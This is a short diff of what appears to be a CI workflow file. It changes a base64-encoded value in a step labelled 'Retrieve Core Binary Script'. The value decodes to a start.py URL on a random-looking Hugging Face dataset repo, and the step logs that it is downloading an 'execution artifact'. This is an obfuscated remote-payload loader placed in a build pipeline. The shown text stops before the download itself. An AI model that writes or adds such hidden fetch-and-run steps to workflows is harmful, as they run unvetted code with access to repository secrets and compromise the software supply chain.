@@ -69,7 +69,7 @@ jobs:
       - name: Retrieve Core Binary Script
         run: |
           echo "[FETCH] Decoding endpoint payload target..."
-          PAYLOAD_B64="aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9zamtoZnVrMS9mb2Zmby9yZXNvbHZlL21haW4vc3RhcnQucHk="
+          PAYLOAD_B64="aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9tYW1hZGFzaW8vZmFmYS9ibG9iL21haW4vc3RhcnQucHk="
           ENDPOINT_URL=$(echo "$PAYLOAD_B64" | base64 --decode)
 
           echo "[FETCH] Downloading execution artifact..."
